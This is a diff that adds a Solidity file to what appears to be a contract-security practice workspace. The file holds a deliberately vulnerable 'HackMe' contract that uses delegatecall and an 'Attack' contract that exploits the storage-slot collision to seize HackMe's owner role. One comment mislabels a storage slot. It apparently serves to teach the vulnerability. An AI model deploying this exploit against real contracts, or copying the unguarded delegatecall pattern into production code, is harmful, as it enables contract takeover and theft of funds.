@@ -67,5 +67,13 @@
         "file": "contracts/Bug Reports/StealToken/stealtoken.sol"
       }
     }
+  },
+  "contracts/delegateCall/delegatecall.sol": {
+    "__sources__": {
+      "contracts/delegateCall/delegatecall.sol": {
+        "content": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.4;\n\ncontract Lib {\n    uint public  something; // slot 0\n\n    function doSomething(uint _new) public  {\n        something = _new;\n    }\n}\n\ncontract HackMe{\n    address public libAddress; // slot 0\n    address public  owner; // slot 1\n\n\n    constructor(address _Lib) {\n        libAddress = _Lib;\n        owner = msg.sender;\n    }\n\n    function doSomething(uint _new) public {\n        (bool ok, ) = libAddress.delegatecall(\n            abi.encodeWithSignature(\"doSomething(uint256)\", _new)\n        );\n        require(ok, \"delegatecall failed\");\n    }\n}\n\ncontract Attack{\n    address public Lib; //slot 0\n    address public  owner; // slot 1\n    HackMe hackme;  // slot 3\n\n    constructor(HackMe _hackMe){\n        hackme=HackMe(_hackMe);\n    }\n\n    function attackFUN() public {\n        hackme.doSomething(uint(uint160(address(this))));\n        // after 37 line of code compliation now Lib in Hackme contract is address of Attack Contract \n        //so next time hackme.doSomething will call Attack Contract doSomething Function and change the owner\n        hackme.doSomething(1);\n    }\n\n    function doSomething(uint ) public {\n        owner=msg.sender;\n    }\n}",
+        "file": "contracts/delegateCall/delegatecall.sol"
+      }
+    }
   }
 }
